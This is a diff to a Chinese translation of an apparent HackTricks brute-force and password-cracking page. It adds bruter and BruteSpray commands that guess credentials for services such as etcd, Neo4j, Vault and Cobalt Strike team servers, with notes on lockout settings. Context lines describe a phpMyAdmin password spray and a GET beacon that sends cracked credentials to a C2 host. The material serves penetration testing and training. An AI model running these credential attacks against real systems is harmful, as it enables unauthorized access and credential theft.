@@ -105,6 +105,19 @@ Finished in 0.920s.
 - 通过微型 HTTP GET 信标**外传命中结果**，例如 `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>`（服务代码如 `1=PMA`、`2=MySQL`、`3=FTP`、`4=Postgres`），同时重复使用常见浏览器 User-Agent 以融入正常流量。
 - **phpMyAdmin 密码喷洒**可通过 `GET /index.php?lang=en` 对约 80 个可能的路径进行暴力破解，检测 PMA 标记（`pmahomme` 主题/`phpmyadmin.css`/`navigation.php`），并解析 `codemirror.css?v=X.Y.Z`，据此选择身份验证方式：版本 `<4.9` 接受 GET 参数 `pma_username`/`pma_password`；版本 `>=4.9` 使用 POST，并提交 `server=1`、CSRF `token` 以及相同的凭据。
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>从扫描文件进行暴力破解
+
+要测试端口扫描发现的每项服务，而不是为每项服务启动一个工具，[BruteSpray](https://github.com/x90skysn3k/brutespray) 和 [bruter](https://github.com/vflame6/bruter) 会读取 Nmap（GNMAP/XML）、Nessus、和 Nexpose 的输出，并为每项发现的服务选择相应模块。<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>服务
 
 按服务名称的字母顺序排列。
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [暴力破解工具](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Cobalt Strike 团队服务器
+
+操作人员使用一个共享密码连接到团队服务器，因此没有用户名可供猜测：只会尝试密码。<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -156,7 +177,7 @@ msf> use auxiliary/scanner/couchdb/couchdb_login
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 5984 http-get /
 ```
 
-### Docker Registry
+### <span class="translation-source-anchor" id="docker-registry"></span>Docker 注册表
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/wordlists/password.lst 10.10.10.10 -s 5000 https-get /v2/
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+有关未经身份验证的访问和基于令牌的 2.x API，请参阅 [Pentesting InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md)。
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+默认情况下，Neo4j 在 3 次登录失败后会锁定账户 5 秒；即使密码正确，锁定的账户也会被拒绝访问，因此不受限制地猜测密码可能会错过正确密码。<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### <span class="translation-source-anchor" id="vault-hashicorp"></span>Vault（HashiCorp）
+
+Vault 的用户锁定功能默认对 `userpass`、`ldap` 和 `approle` 身份验证方法启用：登录失败 5 次后，用户将被锁定 15 分钟；在锁定期结束之前，用户无法登录。<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -729,7 +782,7 @@ gpg2john private_pgp.key #This will generate the hash and save it in a file
 john --wordlist=/usr/share/wordlists/rockyou.txt ./hash
 ```
 
-### Cisco
+### <span class="translation-source-anchor" id="cisco"></span>思科
 
 <figure><img src="../images/image (663).png" alt=""><figcaption></figcaption></figure>
 
@@ -778,7 +831,7 @@ hash-identifier
 - **Rockyou**
 - [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
 - [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
-- [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+- [**Seclists - 密码**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
 ### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**密码字典生成工具**
 
@@ -1040,4 +1093,9 @@ hashcat --example-hashes | grep -B1 -A2 "NTLM"
 - [15] [hate_crack 的 LLM 目标策略](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [bkcrack 用法](https://github.com/kimci86/bkcrack/blob/master/readme.md)
 - [17] [bkcrack 已知明文教程](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [BruteSpray 仓库和使用方法](https://github.com/x90skysn3k/brutespray)
+- [19] [bruter 仓库和使用方法](https://github.com/vflame6/bruter)
+- [20] [Cobalt Strike 用户指南：启动 Team Server](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Neo4j 配置设置：`dbms.security.auth_max_failed_attempts` 和 `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Vault 用户锁定](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
